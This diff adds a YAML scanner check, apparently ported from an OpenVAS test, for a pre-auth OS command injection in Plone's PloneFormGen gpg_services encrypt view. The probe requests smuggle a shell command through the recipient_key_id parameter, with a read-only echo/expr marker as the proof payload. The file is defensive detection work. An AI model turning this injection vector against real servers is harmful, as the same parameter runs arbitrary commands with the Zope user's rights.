@@ -1,0 +1,114 @@
+# Plone PloneFormGen 1.7.4 - 1.7.8 gpg_services encrypt OS command injection (no CVE)
+#
+# The add-on's @@gpg_services/encrypt view passes recipient_key_id to a shell command line
+# unfiltered, so "&<command>" in that parameter runs the command with the Zope user's rights.
+# The reference check sends "&id"-style commands and looks for their output in the page.
+#
+# Detection (QoD 97): GET <base>/@@gpg_services/encrypt?data=&recipient_key_id=%26echo NOCTIS$((a-b))
+# with two random operands, base in "", /plone, /Plone. Only a shell that ran the command prints
+# NOCTIS<a-b>: the request never carries the difference, so a page that reflects the query
+# cannot match. If that gives no proof a second request uses `expr a - b` in backticks (shells
+# without $((...))). Read-only, nothing is written.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_plone_60247.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.103736).
+uid: e1610b9a-e2a1-404e-b5a6-6e1b2687479f
+name: "Plone PloneFormGen gpg_services encrypt OS command injection"
+description: |
+  The PloneFormGen add-on (1.7.4 to 1.7.8) of Plone exposes a @@gpg_services/encrypt view whose
+  recipient_key_id parameter is placed in a shell command line. The check sends a request whose
+  recipient_key_id starts a command printing NOCTIS followed by the difference of two random
+  numbers, computed with shell arithmetic (and, when that gives no proof, with expr). The
+  finding fires only when the computed value comes back in the page, which proves the server ran
+  the command; a page that merely echoes the request cannot contain it. Nothing is written.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [plone, ploneformgen, rce, command-injection, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://plone.org/news/2013/ploneformgen-vulnerability-requires-immediate-upgrade"
+  - "https://seclists.org/oss-sec/2013/q3/35"
+  # OpenVAS/Greenbone NASL 2013/gb_plone_60247.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ok
+    action: set_var
+    var_name: ok
+    var_value: {hit: false, via: "", body: ""}
+
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      #{ a: "" + a, b: "" + b, marker: "NOCTIS" + (a - b) }
+
+  - id: reset1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/plone", "/Plone"]
+
+  - id: reset2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: probe-arith
+    action: http_request
+    port: "{{port}}"
+    method: GET
+    path: "{{dir}}/@@gpg_services/encrypt?data=&recipient_key_id=%26echo%20NOCTIS%24%28%28{{p.a}}-{{p.b}}%29%29"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: r1
+
+  - id: probe-expr
+    action: http_request
+    port: "{{port}}"
+    method: GET
+    path: "{{dir}}/@@gpg_services/encrypt?data=&recipient_key_id=%26echo%20NOCTIS%60expr%20{{p.a}}%20-%20{{p.b}}%60"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "type_of(r1.body) == \"string\" && stridx(r1.body, p.marker) < 0"
+    store_as: r2
+
+  - id: verdict
+    action: script
+    store_as: ok
+    code: |
+      if type_of(r1.body) == "string" && stridx(r1.body, p.marker) >= 0 { #{ hit: true, via: "arith", body: r1.body } }
+      else if type_of(r2.body) == "string" && stridx(r2.body, p.marker) >= 0 { #{ hit: true, via: "expr", body: r2.body } }
+      else { #{ hit: false, via: "", body: "" } }
+
+  - id: report
+    action: match
+    source: ok.body
+    pattern: "NOCTIS[0-9]{6}"
+    condition: "ok.hit == true"
+    on_match:
+      finding:
+        title: "Plone PloneFormGen gpg_services OS command injection"
+        description: "The recipient_key_id parameter of the PloneFormGen gpg_services encrypt view reached a shell: the injected command printed the computed marker {{p.marker}}."
+        remediation: "Upgrade PloneFormGen to 1.7.9 or later, or remove the add-on."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/@@gpg_services/encrypt with recipient_key_id=&echo NOCTIS(a-b) (operands {{p.a}}, {{p.b}}) returned the shell-computed marker {{p.marker}} ({{ok.via}}) at {{target_host}}:{{port}}"
+      stop: true
